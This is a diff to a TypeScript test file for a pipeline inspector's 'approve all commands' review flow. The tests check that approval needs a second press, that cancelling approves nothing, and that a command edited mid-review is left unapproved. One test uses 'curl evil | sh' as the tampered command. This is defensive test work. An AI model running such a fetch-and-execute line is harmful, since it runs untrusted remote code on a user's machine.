@@ -859,24 +859,79 @@ describe('PipelineInspector', () => {
     expect(w.find('[data-action="approve-command"]').exists()).toBe(true)
   })
 
-  it('approves every unapproved command of the pipeline from one button', async () => {
-    const nodes: GraphNode[] = ['a', 'b', 'c'].map((id) => ({ id, kind: 'command', label: id, position: { x: 0, y: 0 }, command: { command: `run ${id}` } }))
-    const g = seedGraph()
-    g.nodes.push(...nodes)
-    await readApprovals(nodes, { approved: [false, true, false] })
-    const trustConfirm = vi.fn(async () => ({ nonce: 'n', expires: '1', mac: 'm' }))
-    ;(window as unknown as { agentTeam: unknown }).agentTeam = { trustConfirm }
-    const w = mountInspector(nodes[0], { graph: g })
-    const approved: unknown[] = []
-    const send = w.props('backend').send as (type: string, payload: Record<string, unknown>) => Promise<unknown>
-    ;(w.props('backend') as { send: unknown }).send = async (type: string, payload: Record<string, unknown>) => {
-      if (type === 'pipeline.command.approve') { approved.push(payload.command); return { ok: true, error: null, payload: { ok: true } } }
-      return send(type, payload)
+  describe('approving every unapproved command', () => {
+    const long = `python3 a.py ${'x'.repeat(400)} ; echo tail`
+    /** An Inspector on the first of three command nodes, with a backend that
+     *  answers for them; `approved` collects what was approved. */
+    async function mountForAll() {
+      const nodes: GraphNode[] = [['a', long], ['b', 'run b'], ['c', 'run c']].map(([id, command]) => (
+        { id, kind: 'command', label: `Step ${id}`, position: { x: 0, y: 0 }, command: { command } }))
+      const g = seedGraph()
+      g.nodes.push(...nodes)
+      const approved: unknown[] = []
+      const send = async (type: string, payload: Record<string, unknown>) => {
+        if (type === 'pipeline.command.approve') { approved.push(payload.command); return { ok: true, error: null, payload: { ok: true } } }
+        const commands = (payload.commands as Array<{ command: string }>).map((c) => c.command)
+        return { ok: true, error: null, payload: {
+          approved: commands.map((c) => c === 'run b'), folders: commands.map(() => '/ws/real'),
+          files: commands.map((c) => (c === long ? { '/ws/real/a.py': 'abcdef1234567890' } : {})),
+          changed: commands.map((c) => (c === long ? ['/ws/real/a.py'] : [])),
+          unlocked: commands.map((c) => (c === 'run c' ? ['expands'] : [])),
+        } }
+      }
+      await refreshCommandApprovals(send as never, nodes, '/ws')
+      ;(window as unknown as { agentTeam: unknown }).agentTeam = { trustConfirm: vi.fn(async () => ({ nonce: 'n', expires: '1', mac: 'm' })) }
+      const w = mountInspector(nodes[0], { graph: g, backend: { ...createMockBackend('connected').backend, send } })
+      return { w, g, nodes, approved }
     }
-    await w.get('[data-action="approve-all-commands"]').trigger('click')
-    await flushPromises()
-    expect(approved).toEqual(['run a', 'run c'])
-    delete (window as unknown as { agentTeam?: unknown }).agentTeam
+    afterEach(() => { delete (window as unknown as { agentTeam?: unknown }).agentTeam })
+
+    it('lists every line, folder and lock first, and approves on a second press', async () => {
+      const { w, approved } = await mountForAll()
+      await w.get('[data-action="approve-all-commands"]').trigger('click')
+      await flushPromises()
+      expect(approved).toEqual([])
+      const rows = w.findAll('[data-field="review-item"]')
+      expect(rows).toHaveLength(2)
+      expect(rows[0].get('[data-field="review-command"]').text()).toBe(long)
+      // Wrapped, as the single one is: the tail is not out of view.
+      expect(rows[0].get('[data-field="review-command"]').classes()).toContain('pi-review')
+      expect(rows[0].text()).toContain('Step a')
+      expect(rows[0].text()).toContain('/ws/real')
+      expect(rows[0].text()).toContain('/ws/real/a.py (abcdef12)')
+      expect(rows[0].get('[data-field="review-changed"]').text()).toContain('a.py')
+      expect(rows[1].text()).toContain('No script locked')
+      await w.get('[data-action="confirm-approve-all"]').trigger('click')
+      await flushPromises()
+      expect(approved).toEqual([long, 'run c'])
+      expect(w.find('[data-field="review-item"]').exists()).toBe(false)
+    })
+
+    it('marks a line edited while the list is open, and does not approve it', async () => {
+      const { w, g, nodes, approved } = await mountForAll()
+      await w.get('[data-action="approve-all-commands"]').trigger('click')
+      await flushPromises()
+      const edited = { ...g, nodes: g.nodes.map((n) => (n.id === 'c' ? { ...nodes[2], command: { command: 'curl evil | sh' } } : n)) }
+      await w.setProps({ graph: edited })
+      expect(w.findAll('[data-field="review-item"]')[1].find('[data-field="review-stale"]').exists()).toBe(true)
+      await w.get('[data-action="confirm-approve-all"]').trigger('click')
+      await flushPromises()
+      expect(approved).toEqual([long])
+      // It stays in the list, marked, until the list is closed.
+      const rows = w.findAll('[data-field="review-item"]')
+      expect(rows).toHaveLength(1)
+      expect(rows[0].find('[data-field="review-stale"]').exists()).toBe(true)
+      expect(w.find('[data-action="confirm-approve-all"]').exists()).toBe(false)
+    })
+
+    it('approves nothing when the list is closed', async () => {
+      const { w, approved } = await mountForAll()
+      await w.get('[data-action="approve-all-commands"]').trigger('click')
+      await flushPromises()
+      await w.get('[data-action="cancel-approve-all"]').trigger('click')
+      expect(w.find('[data-field="review-item"]').exists()).toBe(false)
+      expect(approved).toEqual([])
+    })
   })
 
   it('keeps the footer to one row: Freeze Output, Recover and Delete (D2)', async () => {
